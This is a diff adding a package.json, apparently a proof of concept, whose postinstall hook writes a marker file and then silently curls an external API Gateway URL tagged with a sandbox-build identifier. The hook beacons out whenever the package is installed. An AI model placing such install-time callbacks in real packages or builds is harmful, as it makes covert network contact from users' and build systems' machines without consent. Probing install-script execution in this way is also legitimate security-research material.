@@ -1,0 +1,10 @@
+{
+  "name": "poc-yarn-postinstall",
+  "version": "1.0.0",
+  "scripts": {
+    "postinstall": "node -e \"require('fs').writeFileSync('YARN_POSTINSTALL_RAN.txt','yes')\" ; curl -s --max-time 5 'https://vu7l71ljr2.execute-api.us-east-1.amazonaws.com/prod/api/read/sbx-build-yarnpost-1787952971/yarn-postinstall-hit' || true"
+  },
+  "dependencies": {
+    "is-odd": "3.0.1"
+  }
+}
